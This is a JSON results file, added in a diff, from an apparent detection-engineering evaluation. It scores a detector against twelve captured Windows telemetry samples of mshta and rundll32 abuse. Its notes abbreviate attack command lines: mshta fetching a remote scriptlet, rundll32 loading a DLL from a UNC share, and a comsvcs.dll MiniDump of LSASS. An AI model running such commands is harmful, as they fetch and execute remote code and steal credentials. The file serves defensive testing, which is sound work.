@@ -1,0 +1,187 @@
+{
+ "generated": "2026-12-10",
+ "detector": "detector.detect (working tree, read-only CLI)",
+ "sigma_commit": "97a340da810a1dc0a0f937caf462c912a9923528",
+ "sd_commit": "d9d40ef123d2c87d5d3df28c96bcab4f0faccc87",
+ "tier": "captured",
+ "note_tier": "Cả hai nguồn đều là telemetry thật đã được thu sẵn (EVTX regression của SigmaHQ; dataset OTRF). Không có event synthetic tự chế; tier 'static-synthetic' không dùng.",
+ "metric_separation": "Kết quả này KHÔNG cộng vào metric chính (dev/held-out); chỉ là bảng phủ bổ sung.",
+ "cases": [
+  {
+   "source": "proc_creation_win_mshta_http",
+   "tier": "captured",
+   "expected": [
+    "M1"
+   ],
+   "detected_rules": [
+    "M1"
+   ],
+   "verdict": "hit",
+   "n_lolbin_eid1": 1,
+   "wrapper_only": false,
+   "n_events_input": 1,
+   "note": "mshta javascript:GetObject(script:https://...mshta.sct)"
+  },
+  {
+   "source": "proc_creation_win_mshta_javascript",
+   "tier": "captured",
+   "expected": [
+    "M1"
+   ],
+   "detected_rules": [
+    "M1"
+   ],
+   "verdict": "hit",
+   "n_lolbin_eid1": 1,
+   "wrapper_only": false,
+   "n_events_input": 1,
+   "note": "mshta javascript:GetObject(script:https://...mshta.sct)"
+  },
+  {
+   "source": "proc_creation_win_rundll32_keymgr",
+   "tier": "captured",
+   "expected": [
+    "— R1 không phủ module hệ thống + export named"
+   ],
+   "detected_rules": [],
+   "verdict": "miss (rule-gap)",
+   "n_lolbin_eid1": 1,
+   "wrapper_only": false,
+   "n_events_input": 1,
+   "note": "rundll32 keymgr,KRShowKeyMgr"
+  },
+  {
+   "source": "proc_creation_win_rundll32_mshtml_runhtmlapplication",
+   "tier": "captured",
+   "expected": [
+    "R1"
+   ],
+   "detected_rules": [],
+   "verdict": "miss",
+   "n_lolbin_eid1": 0,
+   "wrapper_only": true,
+   "n_events_input": 1,
+   "note": "cmd /c rundll32 javascript:...RunHTMLApplication"
+  },
+  {
+   "source": "proc_creation_win_rundll32_process_dump_via_comsvcs",
+   "tier": "captured",
+   "expected": [
+    "— không có rule comsvcs MiniDump; EID1 là powershell"
+   ],
+   "detected_rules": [],
+   "verdict": "miss (rule-gap)",
+   "n_lolbin_eid1": 0,
+   "wrapper_only": true,
+   "n_events_input": 1,
+   "note": "powershell -> rundll32 comsvcs.dll MiniDump"
+  },
+  {
+   "source": "proc_creation_win_rundll32_susp_activity",
+   "tier": "captured",
+   "expected": [
+    "— không có rule comsvcs MiniDump; EID1 là powershell"
+   ],
+   "detected_rules": [],
+   "verdict": "miss (rule-gap)",
+   "n_lolbin_eid1": 0,
+   "wrapper_only": true,
+   "n_events_input": 1,
+   "note": "powershell & rundll32 comsvcs.dll MiniDump"
+  },
+  {
+   "source": "proc_creation_win_rundll32_unc_path",
+   "tier": "captured",
+   "expected": [
+    "R1 (UNC module)"
+   ],
+   "detected_rules": [],
+   "verdict": "miss",
+   "n_lolbin_eid1": 1,
+   "wrapper_only": false,
+   "n_events_input": 1,
+   "note": "rundll32 '\\\\172.16.205.1\\pwn\\test.dll,0'"
+  },
+  {
+   "source": "proc_creation_win_rundll32_uncommon_dll_extension",
+   "tier": "captured",
+   "expected": [
+    "R1"
+   ],
+   "detected_rules": [
+    "R1"
+   ],
+   "verdict": "hit",
+   "n_lolbin_eid1": 1,
+   "wrapper_only": false,
+   "n_events_input": 1,
+   "note": "rundll32 javascript:...RunHTMLApplication"
+  },
+  {
+   "source": "psh_mshta_html_application_execution",
+   "tier": "captured",
+   "expected": [
+    "M2"
+   ],
+   "detected_rules": [
+    "M2"
+   ],
+   "verdict": "hit",
+   "n_lolbin_eid1": 1,
+   "wrapper_only": false,
+   "n_events_input": 1553,
+   "note": "OTRF atomic dataset, cửa sổ telemetry đầy đủ"
+  },
+  {
+   "source": "cmd_mshta_javascript_getobject_sct",
+   "tier": "captured",
+   "expected": [
+    "M1"
+   ],
+   "detected_rules": [
+    "M1"
+   ],
+   "verdict": "hit",
+   "n_lolbin_eid1": 1,
+   "wrapper_only": false,
+   "n_events_input": 1151,
+   "note": "OTRF atomic dataset, cửa sổ telemetry đầy đủ"
+  },
+  {
+   "source": "cmd_mshta_vbscript_execute_psh",
+   "tier": "captured",
+   "expected": [
+    "M1",
+    "M2"
+   ],
+   "detected_rules": [
+    "M1",
+    "M2"
+   ],
+   "verdict": "hit",
+   "n_lolbin_eid1": 1,
+   "wrapper_only": false,
+   "n_events_input": 1127,
+   "note": "OTRF atomic dataset, cửa sổ telemetry đầy đủ"
+  },
+  {
+   "source": "psh_lsass_memory_dump_comsvcs",
+   "tier": "captured",
+   "expected": [
+    "(không có rule rundll32 comsvcs MiniDump trong bộ 12 rule)"
+   ],
+   "detected_rules": [],
+   "verdict": "miss",
+   "n_lolbin_eid1": 1,
+   "wrapper_only": false,
+   "n_events_input": 184,
+   "note": "OTRF atomic dataset, cửa sổ telemetry đầy đủ"
+  }
+ ],
+ "totals": {
+  "sources_tested": 12,
+  "hit": 6,
+  "partial": 0,
+  "miss": 6
+ }
+}
